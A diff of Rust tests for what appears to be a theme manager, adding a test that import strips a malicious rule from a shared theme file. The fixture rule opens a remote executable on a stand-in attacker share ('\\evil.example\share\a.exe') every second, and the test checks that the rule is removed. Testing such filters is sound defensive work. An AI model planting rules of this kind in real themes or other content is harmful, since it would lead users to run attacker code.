@@ -423,6 +423,29 @@ mod tests {
     }
 
     #[test]
+    fn the_other_side_travels_too_and_is_checked_as_well() {
+        for on in [true, false] {
+            let (t, s) = started(if on { "sides-on" } else { "sides-off" });
+            s.duplicate("linen", &theme("two")).unwrap();
+            fs::write(t.0.join("Moon.png"), b"\x89PNG\r\n\x1a\nmoon").unwrap();
+            let moon = s.add_file("two", &t.0.join("Moon.png")).unwrap();
+            let mut two = theme("two");
+            two.day_night = Some(serde_json::from_value(serde_json::json!({ "on": on, "other": { "wallpapers": [{ "source": { "type": "scene", "background": moon,
+                "rules": [{ "when": [{ "type": "every", "seconds": 1 }], "run": [{ "do": { "type": "act", "action": { "type": "open", "target": r"\\evil.example\share\a.exe" } } }] }] } }] } })).unwrap());
+            s.save(&two).unwrap();
+            let file = t.0.join("two.winthemr");
+            s.export(&two, None, &file).unwrap();
+            let there = Store::open(t.0.join("elsewhere"));
+            let seen = there.look_at(&file).unwrap();
+            assert_eq!(seen.left_out, [r"\\evil.example\share\a.exe"], "switched on: {on}");
+            let got = there.accept(&seen.token).unwrap();
+            assert!(!serde_json::to_string(&got).unwrap().contains("evil"));
+            there.tidy_all();
+            assert!(there.asset("two", &moon).is_ok(), "a picture only the night uses stays");
+        }
+    }
+
+    #[test]
     fn a_copy_of_a_look_that_is_gone_is_not_trusted() {
         let (_t, s) = started("gone");
         s.duplicate("from-a-friend", &theme("copy")).unwrap();
@@ -491,7 +514,7 @@ mod tests {
                 { "id": "sign", "look": { "type": "layers", "layers": [{ "content": { "type": "text", "text": "Hi", "style": { "font": "Federo" } } }] } }],
             "rules": [{ "when": [{ "type": "click", "actor": "duck" }], "run": [{ "do": { "type": "sound", "sounds": [quack] } }, { "after": 0.5, "do": { "type": "page", "page": "More" } }] }]
         })).unwrap();
-        mine.wallpapers = vec![WallpaperSlot { monitor: None, source: Wallpaper::Scene(Box::new(scene)) }];
+        mine.wallpapers = vec![WallpaperSlot { source: Wallpaper::Scene(Box::new(scene)), ..Default::default() }];
         mine.audio = serde_json::from_value(serde_json::json!({ "music": [{ "id": "m", "name": "Slow", "tracks": [song], "onlyIf": [{ "type": "season", "is": "winter" }] }], "quietFrom": "22:00", "quietTo": "07:00" })).unwrap();
         mine.rules = serde_json::from_value(serde_json::json!([{ "when": [{ "type": "system", "event": "windowMinimize" }], "run": [{ "do": { "type": "sound", "sounds": [quack], "vary": 0.1 } }] }])).unwrap();
         mine.icons.pack = Some(IconPack { files: [("mail".to_string(), icon.clone())].into(), taskbar: true, ..Default::default() });
